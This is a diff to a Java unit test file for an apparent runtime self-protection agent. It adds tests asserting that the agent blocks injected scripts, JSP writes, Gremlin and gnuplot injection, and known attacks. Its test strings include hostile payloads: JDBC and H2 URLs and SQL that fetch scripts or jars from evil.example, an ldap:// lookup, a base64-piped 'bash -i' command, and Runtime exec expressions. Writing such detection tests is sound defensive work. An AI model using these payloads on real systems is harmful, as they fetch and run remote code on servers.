@@ -15,15 +15,19 @@ import static io.ohmyrasp.agent.core.Seen.query;
 import static io.ohmyrasp.agent.core.Seen.read;
 import static io.ohmyrasp.agent.core.Seen.redirect;
 import static io.ohmyrasp.agent.core.Seen.resolve;
+import static io.ohmyrasp.agent.core.Seen.script;
 import static io.ohmyrasp.agent.core.Seen.serve;
 import static io.ohmyrasp.agent.core.Seen.sql;
 import static io.ohmyrasp.agent.core.Seen.start;
+import static io.ohmyrasp.agent.core.Seen.startScript;
 import static io.ohmyrasp.agent.core.Seen.startWith;
 import static io.ohmyrasp.agent.core.Seen.template;
 import static io.ohmyrasp.agent.core.Seen.write;
 import static io.ohmyrasp.agent.core.Seen.writeUnserved;
 import static org.junit.jupiter.api.Assertions.assertEquals;
+import static org.junit.jupiter.api.Assertions.assertNull;
 
+import java.util.List;
 import org.junit.jupiter.api.DisplayName;
 import org.junit.jupiter.api.Nested;
 import org.junit.jupiter.api.Test;
@@ -199,6 +203,24 @@ class JudgeTest {
     }
 
     @Test
+    void aScriptIsTheSameInAFileAsOnTheCommandLine() {
+      String[] bash = {"bash", "/data/xxl/gluesource/1_1586699003758.sh", "0", "1"};
+      assertEquals(bash[1], Start.scriptOf(List.of(bash)));
+      assertEquals("/work/run.sh", Start.scriptOf(List.of("sudo", "-u", "app", "/work/run.sh", "x")));
+      assertNull(Start.scriptOf(List.of("sh", "-c", "id")));
+      assertNull(Start.scriptOf(List.of("git", "status")));
+      Seen job = startScript("cd /tmp\ntar czf backup.tgz data", bash).sends("body glueSource", "cd /tmp\ntar czf backup.tgz data\n");
+      job.isBlocked(Choice.RUN_SCRIPT);
+      job.byUser().isRecorded(Choice.RUN_SCRIPT);
+      // The program wrote the script and filled in a name.
+      startScript("cd /tmp\ntar czf backup.tgz data", bash).sends("form directory", "data").isAllowed();
+      // Handing in a script to keep is no attack. Adding to the program's own is one.
+      write("/data/files/backup.sh", "cd /tmp\ntar czf b.tgz data").sends("form file", "cd /tmp\ntar czf b.tgz data").isAllowed();
+      write("/data/plot/1.gnuplot", "set title \"sales\"\nset yrange [0:1]").sends("query title", "sales").isAllowed();
+      write("/data/plot/1.gnuplot", "set title \"a\"\nsystem(\"id\")\n\"\"").sends("query title", "a\"\nsystem(\"id\")\n\"").isBlocked(Choice.WRITE_CODE);
+    }
+
+    @Test
     void theProductsOwnScriptsMayStartPrograms() {
       start("id").through("jdk java.lang.Runtime.exec", "!file org.codehaus.groovy.reflection.CachedMethod.invoke", "made Script1.run")
           .interprets(Content.Kind.SCRIPT, "Runtime.runtime.exec('id')").sends("query page", "2").isRecorded(Choice.START_PROGRAM);
@@ -234,6 +256,10 @@ class JudgeTest {
           .byUser().writes("jsp", "org.apache.catalina.jsp_classpath", "org.apache.jsp", "*.jsp", "/index.jsp");
       log.isBlocked(Choice.WRITE_RUNNABLE);
       write("/srv/shop/pages/news-7.jsp").sends("form title", "news.jsp").byUser().writes(".jsp").isAllowed();
+      Seen named = write("./accounting/webapp/index.jsp").sends("form save", "./accounting/webapp/index.jsp").writes(".jsp");
+      named.isBlocked(Choice.WRITE_RUNNABLE);
+      named.byUser().isRecorded(Choice.WRITE_RUNNABLE);
+      write("/srv/shop/news/7.jsp").sends("path", "/news/7.jsp").writes(".jsp").isAllowed();
       write("/srv/shop/pages/index.jsp").sends("form page", "index.jsp").byUser().writes("/pages/index.jsp").isAllowed();
     }
 
@@ -352,6 +378,24 @@ class JudgeTest {
       evaluate("%{(#a=@java.lang.Runtime@getRuntime())}").sends("header content-type", "%{(#a=@java.lang.Runtime@getRuntime())}")
           .isBlocked(Choice.WRITE_CODE);
       evaluate("new java.net.URL('http://x').text").sends("form script", "new java.net.URL('http://x').text").isBlocked(Choice.WRITE_CODE);
+    }
+
+    @Test
+    void aServerMayBeAskedInAProgrammingLanguage() {
+      String question = "g.V().hasLabel('person').count()";
+      script(question).sends("body gremlin", question).isRecorded(Choice.WRITE_CODE);
+      script(question).sends("body gremlin", question).byStranger().isBlocked(Choice.WRITE_CODE);
+      script("return find('" + "x'); stop('" + "')").sends("query name", "x'); stop('").isBlocked(Choice.WRITE_CODE);
+      // An expression only computes a value for the program. Nobody sends a whole one.
+      evaluate(question).sends("body filter", question).isBlocked(Choice.WRITE_CODE);
+    }
+
+    @Test
+    void whatAScriptFromOutsideDoesIsDecidedOutside() {
+      // The script puts the command together itself, so nothing that was sent holds it.
+      String script = "['to','uch'].join('').execute()";
+      start("touch").through("jdk java.lang.Runtime.exec", "!file org.codehaus.groovy.reflection.CachedMethod.invoke", "made Script1.run")
+          .interprets(Content.Kind.SCRIPT, script).sends("body gremlin", script).isBlocked(Choice.START_PROGRAM);
     }
 
     @Test
@@ -666,6 +710,8 @@ class JudgeTest {
       load("ldap://c1.oast.fun/a").isBlocked(Choice.KNOWN_ATTACK);
       database("jdbc:mysql://evil/x?autoDeserialize=true&queryInterceptors=com.mysql.cj.jdbc.interceptors.ServerStatusDiffInterceptor").isBlocked(Choice.KNOWN_ATTACK);
       database("jdbc:h2:mem:test;INIT=RUNSCRIPT FROM 'http://evil.example/x.sql'").isBlocked(Choice.KNOWN_ATTACK);
+      start("sh", "-c", "$@|sh", ".", "echo", "touch", "/tmp/x;/bin/startfsrv.sh").isBlocked(Choice.KNOWN_ATTACK);
+      start("bash", "-c", "{echo,dG91Y2ggL3RtcC94}|{base64,-d}|{bash,-i}").isBlocked(Choice.KNOWN_ATTACK);
       sql("RUNSCRIPT FROM 'http://evil.example/x.sql'").isBlocked(Choice.KNOWN_ATTACK);
       sql("CALL SQLJ.INSTALL_JAR('http://evil.example/x.jar', 'APP.X', 0)").isBlocked(Choice.KNOWN_ATTACK);
       sql("CREATE ALIAS E AS $$ void e(String c) throws Exception { Runtime.getRuntime().exec(c); } $$").isBlocked(Choice.KNOWN_ATTACK);
